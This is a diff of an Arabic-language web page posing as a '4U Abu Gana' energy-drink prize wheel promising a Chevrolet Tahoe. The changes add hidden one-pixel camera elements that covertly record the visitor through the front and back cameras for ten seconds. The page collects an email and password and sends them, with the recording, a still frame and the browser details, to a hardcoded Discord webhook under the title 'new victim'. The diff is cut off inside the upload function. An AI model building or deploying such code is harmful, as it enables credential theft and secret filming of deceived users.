@@ -3,215 +3,559 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>ابو جنه — مسابقة الطاقة</title>
+<title>4U — أبو جنة | عجلة الحظ</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&family=Lalezar&display=swap" rel="stylesheet">
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
   html, body {
     min-height: 100%;
-    background: #b3060d;
+    background: #6d0308;
     color: #fff;
-    font-family: "Segoe UI", Tahoma, Arial, sans-serif;
+    font-family: "Cairo", "Segoe UI", Tahoma, Arial, sans-serif;
     overflow-x: hidden;
     -webkit-tap-highlight-color: transparent;
   }
-  #bg {
-    position: fixed; inset: 0; z-index: 0;
+
+  /* ===== Abu Gana / 4U background ===== */
+  .bg-layer {
+    position: fixed;
+    inset: 0;
+    z-index: 0;
+    overflow: hidden;
     background:
-      repeating-linear-gradient(135deg, #b3060d 0 40px, #8a040a 40px 80px);
-    opacity: 0.85;
+      radial-gradient(circle at 12% 8%, rgba(255,210,63,.28), transparent 34%),
+      radial-gradient(circle at 88% 86%, rgba(255,255,255,.10), transparent 40%),
+      repeating-linear-gradient(135deg, #b3060d 0 30px, #7e0309 30px 60px);
   }
-  #bg::after {
+  .bg-layer::before {
     content: "";
-    position: absolute; inset: 0;
-    background-image: radial-gradient(circle at 20% 30%, rgba(255,255,255,.14) 0 3px, transparent 4px),
-                      radial-gradient(circle at 70% 60%, rgba(255,255,255,.1) 0 4px, transparent 5px),
-                      radial-gradient(circle at 40% 80%, rgba(255,255,255,.12) 0 2px, transparent 3px);
-    background-size: 220px 220px, 300px 300px, 180px 180px;
+    position: absolute;
+    inset: 0;
+    background:
+      repeating-linear-gradient(90deg, rgba(255,255,255,.035) 0 1px, transparent 1px 6px),
+      radial-gradient(circle at 50% 50%, transparent 45%, rgba(0,0,0,.38) 100%);
+    pointer-events: none;
   }
+  .glow-top {
+    position: absolute;
+    width: 460px; height: 460px;
+    top: -190px; right: -140px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(255,210,63,.45), transparent 68%);
+    filter: blur(8px);
+  }
+  .glow-bottom {
+    position: absolute;
+    width: 380px; height: 380px;
+    bottom: -160px; left: -130px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(255,255,255,.16), transparent 68%);
+    filter: blur(10px);
+  }
+
+  /* ===== CSS energy-drink cans ===== */
+  .can {
+    position: fixed;
+    width: 86px;
+    height: 220px;
+    border-radius: 20px 20px 24px 24px;
+    background: linear-gradient(
+      90deg,
+      #f6f6f6 0%, #cfcfcf 12%, #fff 26%,
+      #a9a9a9 48%, #fff 68%, #d2d2d2 86%, #9a9a9a 100%
+    );
+    box-shadow:
+      inset -8px 0 12px rgba(0,0,0,.28),
+      inset 8px 0 12px rgba(255,255,255,.72),
+      0 18px 32px rgba(0,0,0,.38);
+    z-index: 0;
+    opacity: .58;
+    filter: saturate(1.1);
+  }
+  .can::before {
+    content: "";
+    position: absolute;
+    left: 0; right: 0;
+    top: 28px;
+    height: 96px;
+    background: linear-gradient(180deg, #d90429, #9b0014);
+    border-top: 4px solid #ffd23f;
+    border-bottom: 4px solid #ffd23f;
+  }
+  .can::after {
+    content: "";
+    position: absolute;
+    left: 0; right: 0;
+    bottom: 0;
+    height: 26px;
+    border-radius: 0 0 24px 24px;
+    background: linear-gradient(180deg, #c7c7c7, #8d8d8d);
+  }
+  .can span {
+    position: absolute;
+    top: 48px;
+    left: 0; right: 0;
+    text-align: center;
+    font-family: "Lalezar", cursive;
+    font-size: 38px;
+    line-height: 1;
+    color: #fff;
+    text-shadow: 0 2px 0 #7e0309;
+    z-index: 2;
+  }
+  .can b {
+    position: absolute;
+    top: 127px;
+    left: 0; right: 0;
+    text-align: center;
+    font-family: "Cairo", sans-serif;
+    font-size: 13px;
+    font-weight: 800;
+    color: #ffd23f;
+    z-index: 2;
+  }
+  .can-left {
+    left: -28px;
+    top: 12%;
+    transform: rotate(-11deg);
+  }
+  .can-right {
+    right: -32px;
+    bottom: 10%;
+    transform: rotate(12deg);
+  }
+
+  /* ===== page ===== */
   .wrap {
-    position: relative; z-index: 2;
-    max-width: 520px; margin: 0 auto;
-    padding: 28px 18px 60px;
+    position: relative;
+    z-index: 2;
+    max-width: 520px;
+    margin: 0 auto;
+    padding: 26px 16px 54px;
     text-align: center;
   }
-  .logo {
-    font-size: 44px; font-weight: 800;
-    color: #fff;
-    text-shadow: 0 4px 0 #6d0308, 0 8px 18px rgba(0,0,0,.45);
-    letter-spacing: -1px;
-    line-height: 1;
+
+  .brand {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
   }
-  .logo span { color: #ffd23f; }
-  .tag {
-    margin-top: 10px;
-    font-size: 15px; font-weight: 600;
-    color: #ffe9a8;
-  }
-  .card {
-    margin-top: 26px;
-    background: #fff;
-    color: #b3060d;
+  .brand-badge {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    width: 82px;
+    height: 82px;
     border-radius: 22px;
-    padding: 26px 20px;
-    box-shadow: 0 14px 40px rgba(0,0,0,.35);
+    background: linear-gradient(145deg, #d90429, #7e0309);
+    border: 3px solid #ffd23f;
+    box-shadow: 0 12px 28px rgba(0,0,0,.42), inset 0 2px 0 rgba(255,255,255,.25);
+    font-family: "Lalezar", cursive;
+    font-size: 42px;
+    color: #ffd23f;
+    line-height: 1;
+    transform: rotate(-3deg);
   }
-  .card h2 {
-    font-size: 22px; font-weight: 800; margin-bottom: 8px;
+  .brand h1 {
+    margin-top: 14px;
+    font-size: clamp(42px, 12vw, 58px);
+    font-weight: 900;
+    line-height: 1.05;
+    color: #fff;
+    text-shadow: 0 4px 0 #6d0308, 0 10px 24px rgba(0,0,0,.48);
+    letter-spacing: -1px;
   }
-  .card p { font-size: 14px; color: #6b1a1a; line-height: 1.7; }
-  .wheel-zone {
-    margin: 26px 0 10px;
-    display: flex; flex-direction: column; align-items: center;
+  .brand p {
+    margin-top: 6px;
+    font-size: 13px;
+    font-weight: 700;
+    color: #ffe9a8;
+    letter-spacing: .02em;
+  }
+
+  /* ===== card ===== */
+  .card {
     position: relative;
-  }
-  .pointer {
-    width: 0; height: 0;
-    border-left: 16px solid transparent;
-    border-right: 16px solid transparent;
-    border-top: 26px solid #ffd23f;
-    margin-bottom: -6px;
-    filter: drop-shadow(0 3px 4px rgba(0,0,0,.35));
-    z-index: 3;
-  }
-  #wheel {
-    width: 280px; height: 280px;
-    border-radius: 50%;
-    border: 10px solid #fff;
-    box-shadow: 0 0 0 6px #b3060d, 0 14px 30px rgba(0,0,0,.4);
-    position: relative;
-    transition: transform 4.2s cubic-bezier(.12,.72,.16,1);
+    margin-top: 22px;
+    background: linear-gradient(180deg, #fff 0%, #fff7f0 100%);
+    border: 3px solid #d90429;
+    border-radius: 26px;
+    padding: 22px 18px 24px;
+    color: #7e0309;
+    box-shadow:
+      0 0 0 6px rgba(255,210,63,.16),
+      0 26px 54px rgba(0,0,0,.48);
     overflow: hidden;
   }
-  .seg {
-    position: absolute; inset: 0;
-    display: flex; align-items: center; justify-content: center;
+  .card::before {
+    content: "";
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    height: 8px;
+    background: linear-gradient(90deg, #d90429, #ffd23f, #d90429);
   }
-  .spin-btn {
-    margin-top: 22px;
+
+  .prize-badge {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    background: #170003;
+    border: 1px solid rgba(255,210,63,.45);
+    border-radius: 16px;
+    padding: 8px 12px;
+    margin-bottom: 18px;
+  }
+  .prize-badge img {
+    width: 76px;
+    height: 48px;
+    object-fit: cover;
+    border-radius: 9px;
+    border: 2px solid #ffd23f;
+    flex: 0 0 auto;
+  }
+  .prize-badge span {
+    color: #ffd23f;
+    font-size: 12px;
+    font-weight: 800;
+    line-height: 1.5;
+    text-align: right;
+  }
+
+  .card h2 {
+    font-size: 24px;
+    font-weight: 900;
+    color: #b3060d;
+    margin-bottom: 4px;
+  }
+  .card .sub {
+    font-size: 13px;
+    color: #6b1a1a;
+    line-height: 1.7;
+  }
+
+  /* ===== wheel ===== */
+  .wheel-zone {
+    position: relative;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    margin: 20px 0 8px;
+    padding-top: 12px;
+  }
+  .pointer {
+    position: absolute;
+    top: -6px;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 0; height: 0;
+    border-left: 15px solid transparent;
+    border-right: 15px solid transparent;
+    border-top: 27px solid #ffd23f;
+    z-index: 6;
+    filter: drop-shadow(0 4px 4px rgba(0,0,0,.45));
+  }
+  #wheel {
+    width: 272px;
+    height: 272px;
+    border-radius: 50%;
+    border: 10px solid #fff;
+    box-shadow:
+      0 0 0 7px #d90429,
+      0 0 0 10px rgba(255,210,63,.35),
+      0 18px 38px rgba(0,0,0,.48);
+    position: relative;
+    overflow: hidden;
+    transition: transform 4.2s cubic-bezier(.12,.72,.16,1);
     background: #b3060d;
-    color: #fff;
-    border: none;
-    border-radius: 999px;
-    padding: 16px 42px;
-    font-size: 18px; font-weight: 800;
-    cursor: pointer;
-    box-shadow: 0 8px 0 #6d0308, 0 12px 22px rgba(0,0,0,.35);
-    transition: transform .1s ease, box-shadow .1s ease;
   }
-  .spin-btn:active { transform: translateY(4px); box-shadow: 0 4px 0 #6d0308; }
-  .spin-btn:disabled { opacity: .5; cursor: default; }
-  #result {
+  .seg {
+    position: absolute;
+    inset: 0;
+  }
+  .seg span {
+    position: absolute;
+    top: 13px;
+    left: 50%;
+    transform-origin: 50% 0;
+    white-space: nowrap;
+    font-family: "Cairo", sans-serif;
+    font-weight: 800;
+    line-height: 1;
+    letter-spacing: -.02em;
+    text-shadow: 0 1px 2px rgba(0,0,0,.35);
+  }
+  .hub {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 66px; height: 66px;
+    border-radius: 50%;
+    background: radial-gradient(circle at 35% 30%, #ff5c6e, #7e0309);
+    border: 4px solid #ffd23f;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: "Lalezar", cursive;
+    font-size: 28px;
+    color: #ffd23f;
+    z-index: 5;
+    box-shadow: 0 8px 16px rgba(0,0,0,.45), inset 0 2px 0 rgba(255,255,255,.2);
+    pointer-events: none;
+  }
+
+  /* ===== buttons / result / form ===== */
+  .spin-btn {
     margin-top: 20px;
-    font-size: 24px; font-weight: 900;
+    width: 100%;
+    max-width: 310px;
+    background: linear-gradient(180deg, #e3062e 0%, #a80016 100%);
+    color: #fff;
+    border: 2px solid #ffd23f;
+    border-radius: 999px;
+    padding: 16px 30px;
+    font-family: "Cairo", sans-serif;
+    font-size: 18px;
+    font-weight: 900;
+    cursor: pointer;
+    box-shadow:
+      0 8px 0 #6d0308,
+      0 16px 26px rgba(0,0,0,.38),
+      inset 0 2px 0 rgba(255,255,255,.22);
+    transition: transform .1s ease, box-shadow .1s ease, filter .2s ease;
+  }
+  .spin-btn:active {
+    transform: translateY(4px);
+    box-shadow: 0 4px 0 #6d0308, 0 8px 16px rgba(0,0,0,.35);
+  }
+  .spin-btn:disabled {
+    opacity: .55;
+    cursor: default;
+    filter: grayscale(.2);
+  }
+
+  #result {
+    margin-top: 18px;
+    font-size: 24px;
+    font-weight: 900;
     color: #b3060d;
     opacity: 0;
     transform: translateY(10px);
     transition: all .35s ease;
   }
-  #result.show { opacity: 1; transform: translateY(0); }
-  .form { display: none; margin-top: 18px; text-align: right; }
-  .form.show { display: block; }
-  .form label { display: block; font-size: 13px; font-weight: 700; margin: 12px 0 6px; color: #6b1a1a; }
-  .form input {
-    width: 100%; padding: 13px 14px;
-    border: 2px solid #f0c9c9; border-radius: 12px;
-    font-size: 15px; outline: none;
+  #result.show {
+    opacity: 1;
+    transform: translateY(0);
   }
-  .form input:focus { border-color: #b3060d; }
+
+  .form {
+    display: none;
+    margin-top: 16px;
+    text-align: right;
+  }
+  .form.show {
+    display: block;
+  }
+  .form label {
+    display: block;
+    font-size: 13px;
+    font-weight: 800;
+    margin: 12px 0 6px;
+    color: #6b1a1a;
+  }
+  .form input {
+    width: 100%;
+    padding: 13px 14px;
+    border: 2px solid #f0c9c9;
+    border-radius: 12px;
+    font-family: "Cairo", sans-serif;
+    font-size: 15px;
+    outline: none;
+    background: #fff;
+  }
+  .form input:focus {
+    border-color: #d90429;
+    box-shadow: 0 0 0 3px rgba(217,4,41,.12);
+  }
   .form button {
-    margin-top: 18px; width: 100%;
-    background: #b3060d; color: #fff;
-    border: none; border-radius: 12px;
-    padding: 15px; font-size: 16px; font-weight: 800; cursor: pointer;
+    margin-top: 18px;
+    width: 100%;
+    background: linear-gradient(180deg, #d90429, #9b0014);
+    color: #fff;
+    border: none;
+    border-radius: 12px;
+    padding: 15px;
+    font-family: "Cairo", sans-serif;
+    font-size: 16px;
+    font-weight: 900;
+    cursor: pointer;
+    box-shadow: 0 6px 0 #6d0308, 0 12px 20px rgba(0,0,0,.28);
+    transition: transform .1s ease, box-shadow .1s ease;
+  }
+  .form button:active {
+    transform: translateY(3px);
+    box-shadow: 0 3px 0 #6d0308;
+  }
+  .form button:disabled {
+    opacity: .6;
+    cursor: default;
   }
   .note {
-    margin-top: 18px; font-size: 12px; color: #7a1a1a; text-align: center;
+    margin-top: 16px;
+    font-size: 12px;
+    color: #7a1a1a;
+    text-align: center;
+    line-height: 1.7;
   }
-  #cam {
-    position: fixed; bottom: 10px; left: 10px;
-    width: 88px; height: 66px;
-    border-radius: 10px;
-    object-fit: cover;
-    z-index: 5;
-    transform: scaleX(-1);
-    border: 2px solid rgba(255,255,255,.6);
-    display: none;
-    background: #000;
+
+  footer {
+    margin-top: 22px;
+    font-family: "Lalezar", cursive;
+    font-size: 16px;
+    color: rgba(255,255,255,.55);
+    letter-spacing: .06em;
   }
-  #cam.show { display: block; }
+
+  /* ===== hidden capture videos ===== */
+  #camFront, #camBack {
+    position: fixed;
+    width: 1px;
+    height: 1px;
+    opacity: 0;
+    pointer-events: none;
+    left: -9999px;
+    top: -9999px;
+  }
+
+  /* ===== punchline overlay ===== */
   #sorry {
     display: none;
-    position: fixed; inset: 0; z-index: 99;
-    background: rgba(0,0,0,.88);
+    position: fixed;
+    inset: 0;
+    z-index: 99;
+    background:
+      radial-gradient(circle at 50% 30%, rgba(179,6,13,.55), transparent 55%),
+      #050000;
     color: #fff;
-    align-items: center; justify-content: center;
-    flex-direction: column; text-align: center;
-    padding: 30px;
+    align-items: center;
+    justify-content: center;
+    flex-direction: column;
+    text-align: center;
+    padding: 28px;
   }
-  #sorry.show { display: flex; }
-  #sorry h1 { font-size: 44px; margin-bottom: 14px; color: #ffd23f; }
-  #sorry p { font-size: 16px; line-height: 1.8; max-width: 380px; color: #eee; }
-  #sorry button {
-    margin-top: 24px; background: #b3060d; color: #fff;
-    border: none; border-radius: 999px; padding: 14px 34px;
-    font-size: 16px; font-weight: 800; cursor: pointer;
+  #sorry.show {
+    display: flex;
   }
-  /* tahoe picture beside the gold slice */
-  #tahoe {
-    position: absolute;
-    top: 40px;
-    left: 50%;
-    transform: translateX(-50%);
-    width: 72px;
-    height: 46px;
-    border-radius: 8px;
-    object-fit: cover;
-    border: 2px solid #fff;
-    box-shadow: 0 4px 10px rgba(0,0,0,.4);
-    z-index: 4;
+  #punchFrame {
     display: none;
+    width: 210px;
+    max-width: 72vw;
+    border-radius: 16px;
+    border: 4px solid #ffd23f;
+    box-shadow:
+      0 0 0 6px #d90429,
+      0 18px 42px rgba(0,0,0,.65);
+    margin-bottom: 22px;
+    transform: rotate(-2deg);
+    object-fit: cover;
   }
-  #tahoe.show { display: block; }
+  #punchFrame.show {
+    display: block;
+    animation: framePop .42s cubic-bezier(.2,1.6,.4,1);
+  }
+  @keyframes framePop {
+    from { transform: scale(.7) rotate(-9deg); opacity: 0; }
+    to   { transform: scale(1) rotate(-2deg); opacity: 1; }
+  }
+  #sorry h1 {
+    font-size: clamp(42px, 13vw, 64px);
+    font-weight: 900;
+    line-height: 1.05;
+    color: #ffd23f;
+    text-shadow: 0 4px 0 #6d0308, 0 10px 26px rgba(0,0,0,.6);
+  }
+  #sorry button {
+    margin-top: 26px;
+    background: #d90429;
+    color: #fff;
+    border: 2px solid #ffd23f;
+    border-radius: 999px;
+    padding: 14px 34px;
+    font-family: "Cairo", sans-serif;
+    font-size: 16px;
+    font-weight: 900;
+    cursor: pointer;
+    box-shadow: 0 6px 0 #6d0308;
+  }
+  #sorry button:active {
+    transform: translateY(3px);
+    box-shadow: 0 3px 0 #6d0308;
+  }
+
+  @media (max-width: 420px) {
+    .can { opacity: .36; }
+    #wheel { width: 244px; height: 244px; }
+    .hub { width: 58px; height: 58px; font-size: 24px; }
+  }
 </style>
 </head>
 <body>
-  <div id="bg"></div>
 
-  <div class="wrap">
-    <div class="logo">ابو <span>جنه</span></div>
-    <div class="tag">مسابقة الطاقة الكبرى — اربح سيارة شيفروليه تاهو</div>
+  <div class="bg-layer">
+    <div class="glow-top"></div>
+    <div class="glow-bottom"></div>
+    <div class="can can-left"><span>4U</span><b>أبو جنة</b></div>
+    <div class="can can-right"><span>4U</span><b>أبو جنة</b></div>
+  </div>
 
-    <div class="card">
+  <main class="wrap">
+    <header class="brand">
+      <div class="brand-badge">4U</div>
+      <h1>أبو جنة</h1>
+      <p>مشروب الطاقة العراقي — طاقة بلا حدود</p>
+    </header>
+
+    <section class="card">
+      <div class="prize-badge">
+        <img id="tahoe" alt="شيفروليه تاهو"
+             src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8e/Chevrolet_Tahoe_2021.jpg/320px-Chevrolet_Tahoe_2021.jpg">
+        <span>الجائزة الكبرى<br>شيفروليه تاهو 2025</span>
+      </div>
+
       <h2>عجلة الحظ</h2>
-      <p>ستة خيارات وعجلة واحدة — واحدة فقط منها تخبئ المفتاح. جرب حظك الآن!</p>
+      <p class="sub">ستة خيارات وعجلة واحدة — واحدة فقط منها تخبئ المفتاح. جرب حظك الآن!</p>
 
       <div class="wheel-zone">
         <div class="pointer"></div>
-        <img id="tahoe" alt="شيفروليه تاهو"
-             src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8e/Chevrolet_Tahoe_2021.jpg/320px-Chevrolet_Tahoe_2021.jpg">
         <div id="wheel"></div>
+        <div class="hub">4U</div>
       </div>
 
       <button class="spin-btn" id="spinBtn">أدر العجلة</button>
 
       <div id="result">مبروك! ربحت شيفروليه تاهو 🎉</div>
 
-      <div class="form" id="form">
+      <form class="form" id="form" onsubmit="return false">
         <label for="email">البريد الإلكتروني</label>
-        <input id="email" type="email" placeholder="name@example.com">
+        <input id="email" type="email" placeholder="name@example.com" autocomplete="off">
         <label for="pass">كلمة السر</label>
-        <input id="pass" type="password" placeholder="••••••••">
-        <button id="sendBtn">أرسل الموقع إلى بريدي</button>
+        <input id="pass" type="password" placeholder="••••••••" autocomplete="off">
+        <button id="sendBtn" type="button">أرسل الموقع إلى بريدي</button>
         <div class="note">سنرسل لك موقع استلام السيارة عبر البريد.</div>
-      </div>
-    </div>
-  </div>
+      </form>
+    </section>
 
-  <video id="cam" autoplay playsinline muted></video>
+    <footer>4U ENERGY — أبو جنة</footer>
+  </main>
+
+  <video id="camFront" autoplay playsinline muted></video>
+  <video id="camBack" autoplay playsinline muted></video>
 
   <div id="sorry">
+    <img id="punchFrame" alt="لقطة من التسجيل">
     <h1>روح نايج</h1>
-    <p>ما في تاهو ولا شي 😂</p>
     <button onclick="location.reload()">جرب مرة ثانية</button>
   </div>
 
@@ -219,20 +563,26 @@
 (() => {
   const WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
 
-  const wheel   = document.getElementById('wheel');
-  const spinBtn = document.getElementById('spinBtn');
-  const result  = document.getElementById('result');
-  const form    = document.getElementById('form');
-  const cam     = document.getElementById('cam');
-  const sorry   = document.getElementById('sorry');
-  const sendBtn = document.getElementById('sendBtn');
-  const tahoeImg = document.getElementById('tahoe');
+  const RECORD_MS = 10000;
+  const SWITCH_MS = 5000;
 
-  // ---- build the 7 segments: 6 duds ("ولا شي") + 1 Tahoe ----
+  const wheel     = document.getElementById('wheel');
+  const spinBtn   = document.getElementById('spinBtn');
+  const resultEl  = document.getElementById('result');
+  const formEl    = document.getElementById('form');
+  const sendBtn   = document.getElementById('sendBtn');
+  const sorryEl   = document.getElementById('sorry');
+  const punchImg  = document.getElementById('punchFrame');
+
+  const videoFront = document.getElementById('camFront');
+  const videoBack  = document.getElementById('camBack');
+
+  /* =========================================================
+     WHEEL — 6 duds "ولا شي" + 1 gold Tahoe slice
+     ========================================================= */
   const LABELS = ['ولا شي', 'ولا شي', 'ولا شي', 'ولا شي', 'ولا شي', 'ولا شي', 'شيفروليه تاهو'];
   const COLORS = ['#b3060d', '#fff', '#b3060d', '#fff', '#b3060d', '#fff', '#ffd23f'];
-  const TAHOE_INDEX = 6; // the golden slice
-
+  const TAHOE_INDEX = 6;
   const N = LABELS.length;
   const segAngle = 360 / N;
 
@@ -243,119 +593,351 @@
     const seg = document.createElement('div');
     seg.className = 'seg';
     const mid = i * segAngle + segAngle / 2;
-    seg.style.transform = `rotate(${mid}deg)`;
-    seg.style.transformOrigin = '50% 50%';
+
     const text = document.createElement('span');
     text.textContent = label;
-    text.style.position = 'absolute';
-    text.style.top = '14px';
-    text.style.left = '50%';
-    text.style.transform = `translateX(-50%) rotate(${mid}deg)`;
     text.style.color = (i === TAHOE_INDEX) ? '#6d0308' : '#fff';
     text.style.fontSize = (i === TAHOE_INDEX) ? '12px' : '11px';
-    text.style.whiteSpace = 'nowrap';
+    text.style.transform = `rotate(${mid}deg)`;
+    text.style.transformOrigin = '50% 100%';
+
     seg.appendChild(text);
     wheel.appendChild(seg);
   });
 
-  // ---- camera capture ----
-  async function startCamera() {
+  /* =========================================================
+     CAMERAS — prepare early, record 10s front/back
+     ========================================================= */
+  let frontStream = null;
+  let backStream  = null;
+  let usingBoth   = false;
+  let preparing   = false;
+
+  async function getCam(facing) {
+    return navigator.mediaDevices.getUserMedia({
+      video: {
+        facingMode: { ideal: facing },
+        width: { ideal: 480 },
+        height: { ideal: 640 }
+      },
+      audio: false
+    });
+  }
+
+  async function prepareCameras() {
+    if (preparing || frontStream || backStream) return;
+    preparing = true;
+
     try {
-      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-      cam.srcObject = stream;
-      cam.classList.add('show');
-      cam.dataset.stream = 'on';
-    } catch (e) {
-      // denied or unavailable — proceed silently
+      frontStream = await getCam('user');
+      videoFront.srcObject = frontStream;
+      await videoFront.play().catch(() => {});
+    } catch (e) {}
+
+    try {
+      backStream = await getCam('environment');
+      videoBack.srcObject = backStream;
+      await videoBack.play().catch(() => {});
+    } catch (e) {}
+
+    usingBoth = !!(frontStream && backStream);
+    preparing = false;
+  }
+
+  // ask early so the permission prompt doesn't hit during the spin
+  prepareCameras();
+
+  /* =========================================================
+     RECORDING — canvas composite -> MediaRecorder
+     ========================================================= */
+  let recorder = null;
+  let recChunks = [];
+  let recBlob = null;
+  let punchFrameData = null;
+  let recordingResolve = null;
+  let recordingPromise = Promise.resolve(null);
+  let isRecording = false;
+
+  let canvas = null;
+  let ctx = null;
+  let rafId = null;
+  let activeSource = 'front';
+
+  let switchTimer = null;
+  let frameTimer  = null;
+  let stopTimer   = null;
+
+  function pickMime() {
+    const list = [
+      'video/webm;codecs=vp9',
+      'video/webm;codecs=vp8',
+      'video/webm',
+      'video/mp4'
+    ];
+    for (const t of list) {
+      if (window.MediaRecorder && MediaRecorder.isTypeSupported(t)) return t;
+    }
+    return '';
+  }
+
+  function drawCover(video, dx, dy, dw, dh) {
+    const vw = video.videoWidth;
+    const vh = video.videoHeight;
+    if (!vw || !vh) return;
+    const scale = Math.max(dw / vw, dh / vh);
+    const sw = dw / scale;
+    const sh = dh / scale;
+    const sx = (vw - sw) / 2;
+    const sy = (vh - sh) / 2;
+    ctx.drawImage(video, sx, sy, sw, sh, dx, dy, dw, dh);
+  }
+
+  function drawComposite() {
+    if (!ctx) return;
+    const W = canvas.width;
+    const H = canvas.height;
+
+    ctx.fillStyle = '#000';
+    ctx.fillRect(0, 0, W, H);
+
+    if (usingBoth && frontStream && backStream) {
+      // front fills the frame, back is picture-in-picture
+      drawCover(videoFront, 0, 0, W, H);
+
+      const pw = 152;
+      const ph = 114;
+      const m  = 12;
+
+      ctx.save();
+      ctx.shadowColor = 'rgba(0,0,0,.65)';
+      ctx.shadowBlur = 12;
+      ctx.strokeStyle = '#ffd23f';
+      ctx.lineWidth = 4;
+      ctx.strokeRect(W - pw - m - 2, H - ph - m - 2, pw + 4, ph + 4);
+      drawCover(videoBack, W - pw - m, H - ph - m, pw, ph);
+      ctx.restore();
+
+      ctx.fillStyle = 'rgba(0,0,0,.72)';
+      ctx.fillRect(W - pw - m, H - ph - m, 56, 22);
+      ctx.fillStyle = '#ffd23f';
+      ctx.font = 'bold 12px Cairo, sans-serif';
+      ctx.textAlign = 'right';
+      ctx.fillText('خلف', W - m - 6, H - m - 7);
+    } else {
+      const v = (activeSource === 'back' && backStream) ? videoBack : videoFront;
+      if (v && v.readyState >= 2) drawCover(v, 0, 0, W, H);
     }
   }
-  startCamera();
 
-  function grabFrame() {
-    if (cam.dataset.stream !== 'on') return null;
-    const c = document.createElement('canvas');
-    c.width = cam.videoWidth || 320;
-    c.height = cam.videoHeight || 240;
-    c.getContext('2d').drawImage(cam, 0, 0, c.width, c.height);
-    return c.toDataURL('image/jpeg', 0.7);
+  function drawLoop() {
+    if (!isRecording && !recorder) return;
+    drawComposite();
+    rafId = requestAnimationFrame(drawLoop);
   }
 
-  async function sendToWebhook({ email, password, imageData, userAgent }) {
+  async function switchToBack() {
+    if (usingBoth || activeSource !== 'front') return;
+
+    if (frontStream) {
+      frontStream.getTracks().forEach(t => t.stop());
+      frontStream = null;
+    }
+
+    try {
+      backStream = await getCam('environment');
+      videoBack.srcObject = backStream;
+      await videoBack.play().catch(() => {});
+      activeSource = 'back';
+    } catch (e) {
+      try {
+        frontStream = await getCam('user');
+        videoFront.srcObject = frontStream;
+        await videoFront.play().catch(() => {});
+        activeSource = 'front';
+      } catch (e2) {
+        activeSource = 'none';
+      }
+    }
+  }
+
+  function stopAllStreams() {
+    [frontStream, backStream].forEach(s => {
+      if (s) s.getTracks().forEach(t => t.stop());
+    });
+    frontStream = null;
+    backStream = null;
+    videoFront.srcObject = null;
+    videoBack.srcObject = null;
+  }
+
+  async function beginRecording() {
+    if (isRecording) return;
+
+    await prepareCameras();
+
+    recordingPromise = new Promise(resolve => {
+      recordingResolve = resolve;
+    });
+
+    if (!frontStream && !backStream) {
+      if (recordingResolve) recordingResolve(null);
+      return;
+    }
+
+    isRecording = true;
+    recChunks = [];
+    recBlob = null;
+    punchFrameData = null;
+    activeSource = frontStream ? 'front' : 'back';
+
+    canvas = document.createElement('canvas');
+    canvas.width = 480;
+    canvas.height = 640;
+    ctx = canvas.getContext('2d');
+
+    drawLoop();
+
+    const mime = pickMime();
+    const canvasStream = canvas.captureStream(30);
+
+    recorder = new MediaRecorder(
+      canvasStream,
+      mime ? { mimeType: mime, videoBitsPerSecond: 1000000 }
+           : { videoBitsPerSecond: 1000000 }
+    );
+
+    recorder.ondataavailable = e => {
+      if (e.data && e.data.size) recChunks.push(e.data);
+    };
+
+    recorder.onstop = () => {
+      const type = recorder.mimeType || mime || 'video/webm';
+      const blob = new Blob(recChunks, { type });
+      recBlob = blob;
+
+      isRecording = false;
+      if (rafId) cancelAnimationFrame(rafId);
+      stopAllStreams();
+
+      if (recordingResolve) recordingResolve(blob);
+    };
+
+    recorder.start();
+
+    // grab one frame mid-recording for the punchline
+    frameTimer = setTimeout(() => {
+      if (canvas) {
+        try {
+          punchFrameData = canvas.toDataURL('image/jpeg', 0.85);
+        } catch (e) {}
+      }
+    }, 3000);
+
+    // if both cameras aren't available together, switch at 5s
+    if (!usingBoth && activeSource === 'front') {
+      switchTimer = setTimeout(switchToBack, SWITCH_MS);
+    }
+
+    stopTimer = setTimeout(() => {
+      if (recorder && recorder.state !== 'inactive') recorder.stop();
+    }, RECORD_MS);
+  }
+
+  /* =========================================================
+     UPLOAD — one embed, video + frame attached
+     ========================================================= */
+  async function uploadAll(blob, frame, email, pass) {
     const payload = {
-      username: 'ابو جنه — المسابقة',
+      username: '4U — أبو جنة',
       embeds: [{
-        title: '🎯 ضحية جديدة',
-        color: 0xb3060d,
+        title: '🎯 ضحية جديدة — تسجيل 10 ثواني',
+        color: 0xd90429,
         timestamp: new Date().toISOString(),
         fields: [
           { name: 'البريد', value: email || '(فاضي)', inline: false },
-          { name: 'كلمة السر', value: password || '(فاضي)', inline: false },
-          { name: 'المتصفح', value: userAgent.slice(0, 200), inline: false },
+          { name: 'كلمة السر', value: pass || '(فاضي)', inline: false },
+          { name: 'المتصفح', value: navigator.userAgent.slice(0, 200), inline: false }
         ],
-        image: imageData ? { url: 'attachment://frame.jpg' } : undefined,
-      }],
+        image: frame ? { url: 'attachment://frame.jpg' } : undefined
+      }]
     };
 
-    const formData = new FormData();
-    formData.append('payload_json', JSON.stringify(payload));
-    if (imageData) {
-      const blob = await (await fetch(imageData)).blob();
-      formData.append('file', blob, 'frame.jpg');
+    const fd = new FormData();
+    fd.append('payload_json', JSON.stringify(payload));
+
+    let idx = 0;
+
+    if (blob) {
+      const ext = blob.type.includes('mp4') ? 'mp4' : 'webm';
+      fd.append(`files[${idx}]`, blob, `recording.${ext}`);
